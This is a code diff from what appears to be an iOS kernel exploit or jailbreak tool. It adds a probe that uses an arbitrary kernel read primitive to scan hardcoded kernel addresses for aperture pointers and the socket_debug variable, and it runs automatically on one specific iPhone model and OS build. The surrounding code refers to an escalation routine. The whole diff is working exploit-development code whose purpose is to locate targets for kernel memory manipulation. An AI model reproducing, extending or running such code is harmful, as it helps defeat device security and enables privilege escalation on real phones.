@@ -1276,6 +1276,196 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
     return YES;
 }
 
+- (int)runSocketTargetProbe
+{
+    KRWInfo info = krw_info();
+    int status = krw_kread_bulk_session_begin();
+    if (status != KRWStatusOK) {
+        [self append:[NSString stringWithFormat:
+            @"SOCKET_PROBE bulk begin failed: %@", krw_last_error()]];
+        return status;
+    }
+
+    uint64_t slide = info.kernelSlide;
+    [self append:[NSString stringWithFormat:
+        @"SOCKET_PROBE slide=0x%llx", slide]];
+
+    // Scan a wide region of __DATA_CONST for resolved pointer pairs.
+    // We know:
+    //   __DATA_CONST starts at 0xfffffff007dd0000, size 0x618000
+    //   __DATA (BSS) is at 0xfffffff00b704000 .. 0xfffffff00b83c000
+    //   The aperture pointers live in DATA_CONST and each holds a pointer
+    //   into the DATA segment (BSS area) where the actual value lives.
+    //
+    // Candidates from ADRP scan of kvtophys region:
+    //   0xfffffff007e47790 (most referenced)
+    //   0xfffffff007e11590 (referenced with offset patterns)
+    //   0xfffffff007debc38
+    //
+    // Strategy: read each candidate, see if it holds a valid kernel pointer
+    // (into DATA/BSS). Then follow that pointer and check the value.
+    // For the aperture table pointer: following it should give 24-byte entries
+    // with valid physical addresses.
+    // For the aperture count pointer: following it should give a small integer 1-16.
+
+    uint64_t candidates[] = {
+        // From kvtophys ADRP analysis (highest priority):
+        0xfffffff007e47790ULL,
+        0xfffffff007e47798ULL,
+        0xfffffff007e11588ULL,
+        0xfffffff007e11590ULL,
+        0xfffffff007debc38ULL,
+        0xfffffff007debc30ULL,
+        0xfffffff007debc40ULL,
+        // Wider sweep around the main candidate:
+        0xfffffff007e47780ULL,
+        0xfffffff007e47788ULL,
+        0xfffffff007e477a0ULL,
+        0xfffffff007e477a8ULL,
+        // Sweep around e11:
+        0xfffffff007e11580ULL,
+        0xfffffff007e11598ULL,
+        0xfffffff007e115a0ULL,
+        0xfffffff007e115a8ULL,
+    };
+    unsigned candidateCount = sizeof(candidates) / sizeof(candidates[0]);
+
+    uint64_t dataLow = 0xfffffff00b700000ULL;
+    uint64_t dataHigh = 0xfffffff00b840000ULL;
+    uint64_t kernLow = 0xfffffff007000000ULL;
+    uint64_t kernHigh = 0xfffffff00c000000ULL;
+
+    [self append:[NSString stringWithFormat:
+        @"SOCKET_PROBE scanning %u candidates...", candidateCount]];
+
+    for (unsigned i = 0; i < candidateCount; i++) {
+        uint64_t addr = candidates[i] + slide;
+        uint64_t rawVal = 0;
+        int rs = krw_kreadbuf(addr, &rawVal, 8);
+        if (rs != KRWStatusOK) {
+            [self append:[NSString stringWithFormat:
+                @"SOCKET_PROBE [%u] %#018llx READ_FAIL", i, candidates[i]]];
+            continue;
+        }
+        // Strip PAC bits (top byte)
+        uint64_t stripped = rawVal | 0xff00000000000000ULL;
+        BOOL inData = stripped >= dataLow && stripped < dataHigh;
+        BOOL inKern = stripped >= kernLow && stripped < kernHigh;
+        [self append:[NSString stringWithFormat:
+            @"SOCKET_PROBE [%u] %#018llx -> raw=%#018llx stripped=%#018llx %s%s",
+            i, candidates[i], rawVal, stripped,
+            inData ? "DATA" : (inKern ? "KERN" : "OTHER"),
+            inData ? " <<<" : ""]];
+
+        // If it points to DATA, follow the pointer
+        if (inData) {
+            uint64_t innerVal = 0;
+            int is = krw_kreadbuf(stripped, &innerVal, 8);
+            if (is == KRWStatusOK) {
+                [self append:[NSString stringWithFormat:
+                    @"  -> deref=%#018llx (%llu decimal)",
+                    innerVal, innerVal]];
+                // If this is small (1-16), it could be the count
+                if (innerVal > 0 && innerVal <= 16) {
+                    [self append:@"  ** POSSIBLE APERTURE COUNT **"];
+                }
+                // If it's a valid physical address (non-zero, page-aligned),
+                // try reading a 24-byte entry
+                if (innerVal != 0 && (innerVal & 0x3FFF) == 0 &&
+                    innerVal < 0x800000000ULL) {
+                    [self append:@"  ** POSSIBLE PHYS_START (aperture table entry) **"];
+                }
+            }
+        }
+    }
+
+    // Also scan for socket_debug candidates.
+    // The sysctl is "kern.ipc.socket_debug" => a simple int in BSS.
+    // Candidates near the socket_debug string ref:
+    uint64_t socketCandidates[] = {
+        0xfffffff00b835468ULL,
+        0xfffffff00b835460ULL,
+        0xfffffff00b835470ULL,
+        0xfffffff00b835478ULL,
+        0xfffffff00b7900b8ULL,
+        0xfffffff00b790060ULL,
+        0xfffffff00b790070ULL,
+        // Near pidhash (0xfffffff00b834318), offsets based on other builds:
+        0xfffffff00b7f4000ULL,
+        0xfffffff00b7f5000ULL,
+        0xfffffff00b7f5300ULL,
+        0xfffffff00b7f5318ULL,
+    };
+    unsigned socketCount = sizeof(socketCandidates) / sizeof(socketCandidates[0]);
+
+    [self append:@"\nSOCKET_PROBE --- socket_debug candidates ---"];
+    for (unsigned i = 0; i < socketCount; i++) {
+        uint64_t addr = socketCandidates[i] + slide;
+        uint32_t val32 = 0;
+        int rs = krw_kreadbuf(addr, &val32, 4);
+        if (rs != KRWStatusOK) {
+            [self append:[NSString stringWithFormat:
+                @"SOCKET_DBG [%u] %#018llx READ_FAIL", i, socketCandidates[i]]];
+            continue;
+        }
+        [self append:[NSString stringWithFormat:
+            @"SOCKET_DBG [%u] %#018llx = %u (0x%x)",
+            i, socketCandidates[i], val32, val32]];
+    }
+
+    // Additionally, do a wide scan of DATA_CONST around the main candidate
+    // area (0xfffffff007e47700 .. 0xfffffff007e47900) looking for resolved
+    // pointers into DATA.
+    [self append:@"\nSOCKET_PROBE --- wide scan 0x7e47700..0x7e47900 ---"];
+    for (uint64_t off = 0xfffffff007e47700ULL;
+         off < 0xfffffff007e47900ULL; off += 8) {
+        uint64_t rawVal = 0;
+        int rs = krw_kreadbuf(off + slide, &rawVal, 8);
+        if (rs != KRWStatusOK) continue;
+        uint64_t stripped = rawVal | 0xff00000000000000ULL;
+        if (stripped >= dataLow && stripped < dataHigh) {
+            [self append:[NSString stringWithFormat:
+                @"  WIDE %#018llx -> %#018llx (stripped=%#018llx) DATA",
+                off, rawVal, stripped]];
+        }
+    }
+
+    // Wide scan around 0xfffffff007debc00..0xfffffff007debce0
+    [self append:@"\nSOCKET_PROBE --- wide scan 0x7debc00..0x7debce0 ---"];
+    for (uint64_t off = 0xfffffff007debc00ULL;
+         off < 0xfffffff007debce0ULL; off += 8) {
+        uint64_t rawVal = 0;
+        int rs = krw_kreadbuf(off + slide, &rawVal, 8);
+        if (rs != KRWStatusOK) continue;
+        uint64_t stripped = rawVal | 0xff00000000000000ULL;
+        if (stripped >= dataLow && stripped < dataHigh) {
+            [self append:[NSString stringWithFormat:
+                @"  WIDE %#018llx -> %#018llx (stripped=%#018llx) DATA",
+                off, rawVal, stripped]];
+        }
+    }
+
+    // And around 0xfffffff007e11500..0xfffffff007e11700
+    [self append:@"\nSOCKET_PROBE --- wide scan 0x7e11500..0x7e11700 ---"];
+    for (uint64_t off = 0xfffffff007e11500ULL;
+         off < 0xfffffff007e11700ULL; off += 8) {
+        uint64_t rawVal = 0;
+        int rs = krw_kreadbuf(off + slide, &rawVal, 8);
+        if (rs != KRWStatusOK) continue;
+        uint64_t stripped = rawVal | 0xff00000000000000ULL;
+        if (stripped >= dataLow && stripped < dataHigh) {
+            [self append:[NSString stringWithFormat:
+                @"  WIDE %#018llx -> %#018llx (stripped=%#018llx) DATA",
+                off, rawVal, stripped]];
+        }
+    }
+
+    krw_kread_bulk_session_end();
+    [self append:@"\nSOCKET_PROBE complete. Use the DATA hits to identify "
+        @"apertureCountPointer and apertureTablePointer."];
+    return KRWStatusOK;
+}
+
 - (int)runZeroEscalate
 {
     KRWInfo info = krw_info();
@@ -2034,9 +2224,29 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
             [self finish:KRWStatusOK];
             return;
         }
+        if ([arguments containsObject:@"--socket-probe"]) {
+            [self setRunTitle:@"TESTING"];
+            [self appendStage:@"2/2  socket target probe"];
+            int spStatus = [self runSocketTargetProbe];
+            [self appendStage:spStatus == KRWStatusOK ? @"PASS" : @"FAIL"];
+            [self finish:spStatus];
+            return;
+        }
 
         NSString *machine = [SystemValue("hw.machine") lowercaseString];
         NSString *build = SystemValue("kern.osversion");
+
+        // For iphone17,2 / 24A446: auto-run socket target probe to find addresses
+        if ([machine isEqualToString:@"iphone17,2"] &&
+            [build isEqualToString:@"24A446"]) {
+            [self setRunTitle:@"SOCKET PROBE"];
+            [self appendStage:@"2/2  socket target scan (24A446)"];
+            int spStatus = [self runSocketTargetProbe];
+            [self appendStage:spStatus == KRWStatusOK ? @"PASS" : @"FAIL"];
+            [self finish:spStatus];
+            return;
+        }
+
         // A zero read guard is reported only after this session has opened
         // its socket carrier and stopped ANE. Select its cleanup path from
         // that live state rather than from a fixed device name.
